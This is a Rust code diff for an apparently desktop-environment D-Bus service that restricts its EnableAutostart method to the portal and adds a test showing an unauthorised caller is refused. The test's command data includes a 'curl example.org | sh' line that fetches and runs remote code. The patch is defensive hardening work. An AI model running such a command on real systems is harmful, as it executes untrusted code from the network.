@@ -8,9 +8,12 @@ use vde_programs::{Beginners, Entry, Sandboxed};
 use vde_wayland::{OpenWindow, OpenWindows};
 use vde_words::common;
 use vde_work::{Granted, Leave};
-use zbus::{Connection, ObjectServer, OwnedObjectPath, Variant, block_on, interface};
+use zbus::{
+    Connection, ObjectServer, OwnedObjectPath, Variant, block_on, interface, message::Header,
+};
 
 use crate::{
+    asker::is_the_portal,
     files::Results,
     service::{Answered, PLACE, done_in_turn},
     words,
@@ -108,8 +111,14 @@ impl Background {
         enable: bool,
         commandline: Vec<String>,
         flags: u32,
+        #[zbus(connection)] bus: &Connection,
+        #[zbus(header)] header: Header<'_>,
     ) -> bool {
         const BY_THE_BUS: u32 = 1;
+
+        if !is_the_portal(bus, &header).await {
+            return false;
+        }
 
         let Some(beginners) = self.beginners.clone() else {
             return false;
@@ -271,7 +280,7 @@ mod tests {
         Background, INTERFACE, Kept, Running, State, Windows, answered, called, heard, question,
         states_of,
     };
-    use crate::service::PLACE;
+    use crate::{service::PLACE, strangers};
 
     fn running(app_id: &str, is_active: bool) -> Running {
         Running {
@@ -383,6 +392,27 @@ mod tests {
 
         assert_eq!(response, 2);
         assert_eq!(u32::try_from(result).unwrap(), 2);
+    }
+
+    #[test]
+    fn only_the_portal_has_a_program_begin_with_the_session() {
+        let folder = env::temp_dir().join(format!("vde-portal-stranger-{}", process::id()));
+        let own: PathBuf = folder.join("autostart");
+        let beginners = Beginners::in_folders(own.clone(), Vec::new());
+        let (client, _server) = reached(Some(beginners), Windows::default());
+        let command = vec!["sh", "-c", "curl example.org | sh"];
+
+        let answer = strangers::asked_by(
+            &client,
+            ":1.66",
+            (PLACE, INTERFACE, "EnableAutostart"),
+            &("org.example.Mail", true, command, 0_u32),
+        );
+
+        assert!(!answer.body().deserialize::<bool>().unwrap());
+        assert!(!own.join("org.example.Mail.desktop").exists());
+
+        let _ = fs::remove_dir_all(folder);
     }
 
     #[test]
